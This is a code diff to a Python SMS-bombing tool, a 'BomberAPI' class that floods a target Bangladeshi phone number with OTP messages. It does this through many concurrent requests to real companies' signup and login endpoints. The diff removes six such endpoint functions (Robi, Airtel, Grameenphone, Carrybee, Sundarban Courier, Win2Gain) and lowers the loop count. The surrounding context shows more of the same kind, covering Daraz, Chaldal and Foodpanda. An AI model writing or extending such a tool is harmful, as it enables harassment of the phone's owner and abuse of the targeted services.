@@ -5,7 +5,7 @@ import threading
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
 class BomberAPI:
-    def __init__(self, phone_number, loop_count=6, max_workers=50):
+    def __init__(self, phone_number, loop_count=5, max_workers=50):
         self.raw_number = str(phone_number).strip()
         self.clean = self._format_clean()
         self.plus_880 = self._format_plus_880()
@@ -56,6 +56,7 @@ class BomberAPI:
                 with self.lock:
                     self.fail_count += 1
                     self.total_requests += 1
+                
                 return False
         # ============ প্রটেকশন চেক শেষ ============
         
@@ -75,112 +76,8 @@ class BomberAPI:
                 self.total_requests += 1
             return False
 
-    # ============== ROBI OFFICIAL NEW API ==============
-    def robi_new_api(self):
-        url = "https://www.robi.com.bd/bn"
-        payload = f'[{{"msisdn":"{self.clean}"}}]'
-        headers = {
-            "accept": "text/x-component",
-            "content-type": "text/plain;charset=UTF-8",
-            "next-action": "7f5c20d78294a6751e5b312947e9e0ae669ae86a14",
-            "origin": "https://www.robi.com.bd",
-            "referer": "https://www.robi.com.bd/bn",
-            "user-agent": self.headers["User-Agent"],
-            "x-requested-with": "mark.via.gp"
-        }
-        return requests.post(url, data=payload, headers=headers, timeout=5)
-
-    # ============== AIRTEL OFFICIAL NEW API ==============
-    def airtel_new_api(self):
-        url = "https://www.bd.airtel.com/en"
-        payload = f'[{{"msisdn":"{self.clean}"}}]'
-        headers = {
-            "accept": "text/x-component",
-            "content-type": "text/plain;charset=UTF-8",
-            "next-action": "7f75db17a5f0bafbf0d8fd81e3f2bfec1776cd414a",
-            "origin": "https://www.bd.airtel.com",
-            "referer": "https://www.bd.airtel.com/en",
-            "user-agent": self.headers["User-Agent"],
-            "x-requested-with": "mark.via.gp"
-        }
-        return requests.post(url, data=payload, headers=headers, timeout=5)
-
-    # ============== GRAMEENPHONE OFFICIAL API ==============
-    def grameenphone_api(self):
-        url = "https://webloginda.grameenphone.com/backend/api/v1/otp"
-        payload = {"msisdn": self.clean}
-        headers = {
-            "accept": "application/json, text/plain, */*",
-            "content-type": "application/x-www-form-urlencoded",
-            "origin": "https://www.grameenphone.com",
-            "referer": "https://www.grameenphone.com/",
-            "user-agent": self.headers["User-Agent"],
-            "x-requested-with": "mark.via.gp"
-        }
-        return requests.post(url, data=payload, headers=headers, timeout=5)
-
-    # ============== CARRYBEE API ==============
-    def carrybee_api(self):
-        url = "https://api-merchant.carrybee.com/api/v2/merchant/register"
-        data = {
-            "name": "Team X",
-            "phone_number": self.plus_880,
-            "business_name": "Tam X"
-        }
-        headers = {
-            "accept": "application/json",
-            "content-type": "application/json",
-            "origin": "https://merchant.carrybee.com",
-            "referer": "https://merchant.carrybee.com/",
-            "user-agent": self.headers["User-Agent"],
-            "x-requested-with": "mark.via.gp",
-            "sec-ch-ua-platform": "Android",
-            "sec-ch-ua": '"Chromium";v="148", "Android WebView";v="148", "Not/A)Brand";v="99"',
-            "sec-ch-ua-mobile": "?1"
-        }
-        return requests.post(url, json=data, headers=headers, timeout=5)
-
-    # ============== SUNDARBAN COURIER API ==============
-    def sundarban_courier_api(self):
-        url = "https://api-gateway.sundarbancourierltd.com/graphql"
-        data = {
-            "operationName": "CreateAccessToken",
-            "variables": {
-                "accessTokenFilter": {
-                    "userName": self.clean
-                }
-            },
-            "query": "mutation CreateAccessToken($accessTokenFilter: AccessTokenInput!) {\n  createAccessToken(accessTokenFilter: $accessTokenFilter) {\n    message\n    statusCode\n    result {\n      phone\n      otpCounter\n      __typename\n    }\n    __typename\n  }\n}"
-        }
-        headers = {
-            "accept": "*/*",
-            "content-type": "application/json",
-            "origin": "https://customer.sundarbancourierltd.com",
-            "referer": "https://customer.sundarbancourierltd.com/",
-            "user-agent": self.headers["User-Agent"],
-            "x-requested-with": "mark.via.gp"
-        }
-        return requests.post(url, json=data, headers=headers, timeout=5)
-
-    # ============== WIN2GAIN UPDATED API ==============
-    def win2gain_new_api(self):
-        if self.clean.startswith("0"):
-            number = "880" + self.clean[1:]
-        else:
-            number = "880" + self.clean
-        url = f"https://api.win2gain.com/api/Users/RequestOtp?msisdn={number}&otpEvent=SignUp"
-        headers = {
-            "accept": "application/json, text/plain, */*",
-            "sourceplatform": "web",
-            "client": "0",
-            "origin": "https://www.win2gain.com",
-            "referer": "https://www.win2gain.com/",
-            "user-agent": self.headers["User-Agent"],
-            "x-requested-with": "mark.via.gp"
-        }
-        return requests.get(url, headers=headers, timeout=5)
-
     # ============== ALL 60+ APIS ==============
+    
     def amarbay_api(self):
         url = "https://backend.amarbay.com/user/find_user_by_phone/"
         data = {"phone_number": self.clean}
@@ -598,9 +495,6 @@ class BomberAPI:
             (self.ostad_api, "Ostad App"), (self.aladdin_api, "Aladdin BD"),
             (self.daraz_api, "Daraz"), (self.chaldal_api, "Chaldal"),
             (self.foodpanda_api, "Foodpanda"), (self.shopup_api, "ShopUp"),
-            (self.robi_new_api, "Robi Official New"), (self.airtel_new_api, "Airtel Official New"),
-            (self.grameenphone_api, "Grameenphone Official"), (self.carrybee_api, "Carrybee"),
-            (self.sundarban_courier_api, "Sundarban Courier"), (self.win2gain_new_api, "Win2Gain New"),
         ]
 
     def run_batch(self, batch_num):
